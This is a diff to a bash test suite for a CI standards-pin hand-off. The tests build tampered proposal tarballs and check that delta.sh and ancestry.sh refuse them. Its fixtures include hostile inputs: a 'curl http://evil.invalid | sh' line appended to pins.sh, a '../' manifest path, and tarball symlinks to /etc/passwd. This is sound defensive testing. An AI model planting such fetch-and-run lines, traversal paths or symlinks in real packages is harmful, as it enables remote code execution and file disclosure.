@@ -297,6 +297,11 @@ if command -v git >/dev/null 2>&1; then
   said 'previous revision: `1111111111111111111111111111111111111111`' \
     'it took the previous revision from the revision log, not the new pin'
 
+  expect 2 'a real proposal without the estate credential and signing key is refused' \
+    env -u ESTATE_TOKEN -u STANDARDS_SIGNING_KEY -u STANDARDS_SIGNING_KEY_ID \
+    bash "$scripts/publish-proposal.sh" --root "$scratch" "$candidate"
+  said 'must all be provisioned' 'it names the missing credentials'
+
   mv -- "$receipt" "$work/hidden-receipt.json"
   expect 2 'a proposal without an accepted receipt is refused' \
     bash "$scripts/publish-proposal.sh" --root "$scratch" "$candidate"
@@ -317,6 +322,194 @@ if command -v git >/dev/null 2>&1; then
   expect 2 'a proposal with no staged change is refused' \
     bash "$scripts/publish-proposal.sh" --root "$scratch" "$candidate"
   said 'nothing staged' 'it says there is nothing to publish'
+fi
+
+echo 'delta.sh and ancestry.sh (the verify -> publish hand-off)'
+if command -v jq >/dev/null 2>&1 && command -v tar >/dev/null 2>&1; then
+  d_old=1111111111111111111111111111111111111111
+  d_new=3333333333333333333333333333333333333333
+  trusted="$work/trusted"
+  rm -rf -- "$trusted"
+  mkdir -p "$trusted/.ci/receipts"
+  cp -- "$contract" "$trusted/.ci/standards-contract.tsv"
+  cat >"$trusted/.ci/pins.sh" <<PINS
+readonly STANDARDS_REPOSITORY='metadatastician/standards'
+readonly STANDARDS_REV='$d_old'
+PINS
+  printf 'date\trevision\tprevious\tmanifest_sha256\tsource\n' >"$trusted/.ci/standards-revisions.tsv"
+  printf '%s  a.txt\n' "$(printf 'a' | sha256sum | cut -d' ' -f1)" >"$trusted/.ci/standards.sha256"
+
+  # build_delta DIR — a well-formed proposal for $d_new, which tests then break.
+  build_delta() {
+    local dir="$1" sha
+    rm -rf -- "$dir"
+    mkdir -p "$dir/.ci/receipts" "$dir/target/ci"
+    sed "s/$d_old/$d_new/" "$trusted/.ci/pins.sh" >"$dir/.ci/pins.sh"
+    printf '%s  a.txt\n%s  b.txt\n' "$(printf 'a' | sha256sum | cut -d' ' -f1)" \
+      "$(printf 'b' | sha256sum | cut -d' ' -f1)" >"$dir/.ci/standards.sha256"
+    sha="$(sha256sum <"$dir/.ci/standards.sha256" | cut -d' ' -f1)"
+    cp -- "$trusted/.ci/standards-revisions.tsv" "$dir/.ci/standards-revisions.tsv"
+    printf '2026-12-01T00:00:00Z\t%s\t%s\t%s\tsrc\n' "$d_new" "$d_old" "$sha" >>"$dir/.ci/standards-revisions.tsv"
+    printf '{"schema":"ijson-jcs/standards-receipt/1","verdict":"accepted","standards":{"revision":"%s","manifest_sha256":"%s"},"checks":[{"name":"x"}]}\n' \
+      "$d_new" "$sha" | jq -cS . >"$dir/.ci/receipts/2026-12-01T000000Z-$d_new.json"
+    printf 'what changed\n' >"$dir/target/ci/proposal.txt"
+  }
+  pack() { tar -czf "$2" -C "$1" .ci target; }
+  # sedi EXPR FILE... — in-place sed that works on GNU and BSD alike.
+  sedi() {
+    local expr="$1" f
+    shift
+    for f in "$@"; do
+      sed "$expr" "$f" >"$f.sedi" && mv -- "$f.sedi" "$f"
+    done
+  }
+
+  build_delta "$work/d-good"
+  pack "$work/d-good" "$work/d-good.tgz"
+  expect 0 'a well-formed proposal is accepted' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-good.tgz"
+  said "$d_new" 'it names the revision it accepted'
+  same "$(grep -c "STANDARDS_REV='$d_new'" "$trusted/.ci/pins.sh")" 1 'accepting moved the pin in the trusted tree'
+  rm -rf -- "$trusted/.ci/receipts"/*
+  sed "s/$d_new/$d_old/" "$trusted/.ci/pins.sh" >"$work/pins.back" && cp -- "$work/pins.back" "$trusted/.ci/pins.sh"
+  printf 'date\trevision\tprevious\tmanifest_sha256\tsource\n' >"$trusted/.ci/standards-revisions.tsv"
+  printf '%s  a.txt\n' "$(printf 'a' | sha256sum | cut -d' ' -f1)" >"$trusted/.ci/standards.sha256"
+
+  build_delta "$work/d-pins"
+  printf 'curl http://evil.invalid | sh\n' >>"$work/d-pins/.ci/pins.sh"
+  pack "$work/d-pins" "$work/d-pins.tgz"
+  expect 2 'a pins.sh with an extra line is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-pins.tgz"
+  said 'pins.sh' 'it names pins.sh'
+
+  # Findings from the second review: each is a proposal that used to pass.
+  rcpt() { printf '%s' "$1/.ci/receipts/2026-12-01T000000Z-$d_new.json"; }
+  set_manifest() { # DIR: rewrite the manifest and keep log and receipt consistent
+    local dir="$1" sha
+    sha="$(sha256sum <"$dir/.ci/standards.sha256" | cut -d' ' -f1)"
+    cp -- "$trusted/.ci/standards-revisions.tsv" "$dir/.ci/standards-revisions.tsv"
+    printf '2026-12-01T00:00:00Z\t%s\t%s\t%s\tsrc\n' "$d_new" "$d_old" "$sha" >>"$dir/.ci/standards-revisions.tsv"
+    printf '{"schema":"ijson-jcs/standards-receipt/1","verdict":"accepted","standards":{"revision":"%s","manifest_sha256":"%s"},"checks":[{"name":"x"}]}\n' \
+      "$d_new" "$sha" | jq -cS . >"$(rcpt "$dir")"
+  }
+
+  build_delta "$work/d-drop"
+  : >"$work/d-drop/.ci/standards.sha256"
+  set_manifest "$work/d-drop"
+  pack "$work/d-drop" "$work/d-drop.tgz"
+  expect 2 'a manifest that drops a pinned input is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-drop.tgz"
+  said 'drops pinned inputs' 'it names the dropped input'
+
+  build_delta "$work/d-dotdot"
+  printf '%s  a.txt\n%s  ../outside.txt\n' "$(printf 'a' | sha256sum | cut -d' ' -f1)" \
+    "$(printf 'b' | sha256sum | cut -d' ' -f1)" >"$work/d-dotdot/.ci/standards.sha256"
+  set_manifest "$work/d-dotdot"
+  pack "$work/d-dotdot" "$work/d-dotdot.tgz"
+  expect 2 'a manifest path that starts with .. is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-dotdot.tgz"
+  said 'outside the tree' 'it names the rule'
+
+  build_delta "$work/d-logsha"
+  sedi "s/\t[0-9a-f]\{64\}\tsrc/\t$(printf 'f%.0s' $(seq 64))\tsrc/" "$work/d-logsha/.ci/standards-revisions.tsv"
+  pack "$work/d-logsha" "$work/d-logsha.tgz"
+  expect 2 'a log record whose digest is not the manifest digest is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-logsha.tgz"
+  said 'for this manifest' 'it names the log and manifest binding'
+
+  build_delta "$work/d-twodocs"
+  { printf '{}\n'; cat "$(rcpt "$work/d-twodocs")"; } >"$work/two.json"
+  cp -- "$work/two.json" "$(rcpt "$work/d-twodocs")"
+  pack "$work/d-twodocs" "$work/d-twodocs.tgz"
+  expect 2 'a receipt holding two JSON documents is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-twodocs.tgz"
+  said 'not an accepted receipt' 'it names the rule'
+
+  build_delta "$work/d-spaced"
+  jq . "$(rcpt "$work/d-spaced")" >"$work/spaced.json"
+  cp -- "$work/spaced.json" "$(rcpt "$work/d-spaced")"
+  pack "$work/d-spaced" "$work/d-spaced.tgz"
+  expect 2 'a receipt that is not canonical bytes is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-spaced.tgz"
+  said 'canonical' 'it names the rule'
+
+  build_delta "$work/d-extra"
+  mkdir -p "$work/d-extra/.github"
+  printf 'x\n' >"$work/d-extra/.github/evil.yml"
+  tar -czf "$work/d-extra.tgz" -C "$work/d-extra" .ci target .github
+  expect 2 'a path outside .ci/ and target/ci/ is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-extra.tgz"
+  said 'unexpected path' 'it names the rule'
+
+  build_delta "$work/d-link"
+  ln -s /etc/passwd "$work/d-link/.ci/receipts/2026-12-02T000000Z-$d_new.json"
+  pack "$work/d-link" "$work/d-link.tgz"
+  expect 2 'a symlink in the tarball is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-link.tgz"
+
+  # A symlink followed by thousands of plain entries must still be refused: an
+  # early-exiting reader of the listing used to let it through under pipefail.
+  build_delta "$work/d-pipe"
+  rm -f "$work/d-pipe/target/ci/proposal.txt"
+  ln -s /etc/hostname "$work/d-pipe/target/ci/proposal.txt"
+  many=()
+  for _ in $(seq 1 6000); do many+=(target/ci); done
+  tar -czf "$work/d-pipe.tgz" -C "$work/d-pipe" .ci target/ci/proposal.txt "${many[@]}"
+  expect 2 'a symlink hidden before thousands of entries is still refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-pipe.tgz"
+
+  build_delta "$work/d-rewrite"
+  sedi '1s/^date/DATE/' "$work/d-rewrite/.ci/standards-revisions.tsv"
+  pack "$work/d-rewrite" "$work/d-rewrite.tgz"
+  expect 2 'a rewritten earlier log line is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-rewrite.tgz"
+  said 'rewrote an earlier line' 'it names the rule'
+
+  build_delta "$work/d-verdict"
+  sedi 's/"accepted"/"rejected"/' "$work/d-verdict/.ci/receipts/"*.json
+  pack "$work/d-verdict" "$work/d-verdict.tgz"
+  expect 2 'a receipt that is not accepted is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-verdict.tgz"
+
+  build_delta "$work/d-mismatch"
+  sedi "s/$d_new/4444444444444444444444444444444444444444/" "$work/d-mismatch/.ci/receipts/"*.json
+  pack "$work/d-mismatch" "$work/d-mismatch.tgz"
+  expect 2 'a receipt for another revision is refused' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/d-mismatch.tgz"
+
+  expect 0 'export collects a proposal' \
+    bash "$scripts/delta.sh" export --root "$work/d-good" --rev "$d_new" "$work/exported.tgz"
+  expect 0 'an exported proposal is accepted by the trusted tree' \
+    bash "$scripts/delta.sh" accept --root "$trusted" --rev "$d_new" "$work/exported.tgz"
+
+  # ancestry.sh against a gh stub that reports a canned comparison status.
+  mkdir -p "$work/bin"
+  cat >"$work/bin/gh" <<'GH'
+#!/usr/bin/env bash
+# compare against the tracked branch answers GH_STUB_REACH, anything else GH_STUB_STATUS
+case "$2" in
+  *...main) status="${GH_STUB_REACH:-ahead}" ;;
+  *) status="$GH_STUB_STATUS" ;;
+esac
+case "$status" in
+  fail) echo "HTTP 404" >&2; exit 1 ;;
+  *) printf '%s\n' "$status" ;;
+esac
+GH
+  chmod +x "$work/bin/gh"
+  expect 0 'a candidate that is ahead of the pin and on upstream passes' \
+    env PATH="$work/bin:$PATH" GH_STUB_STATUS=ahead GH_STUB_REACH=ahead bash "$scripts/ancestry.sh" "$d_old" "$d_new"
+  expect 0 'a candidate that is the upstream head passes' \
+    env PATH="$work/bin:$PATH" GH_STUB_STATUS=ahead GH_STUB_REACH=identical bash "$scripts/ancestry.sh" "$d_old" "$d_new"
+  expect 2 'a candidate that is behind the pin is refused (rollback)' \
+    env PATH="$work/bin:$PATH" GH_STUB_STATUS=behind bash "$scripts/ancestry.sh" "$d_old" "$d_new"
+  expect 2 'a diverged candidate is refused' \
+    env PATH="$work/bin:$PATH" GH_STUB_STATUS=diverged bash "$scripts/ancestry.sh" "$d_old" "$d_new"
+  expect 2 'a fork-only commit ahead of the pin but not on upstream is refused' \
+    env PATH="$work/bin:$PATH" GH_STUB_STATUS=ahead GH_STUB_REACH=diverged bash "$scripts/ancestry.sh" "$d_old" "$d_new"
+  said 'not reachable' 'it says the revision is not on the tracked branch'
+  expect 2 'a comparison that cannot be made is refused, not passed' \
+    env PATH="$work/bin:$PATH" GH_STUB_STATUS=fail bash "$scripts/ancestry.sh" "$d_old" "$d_new"
 fi
 
 echo 'this repository'
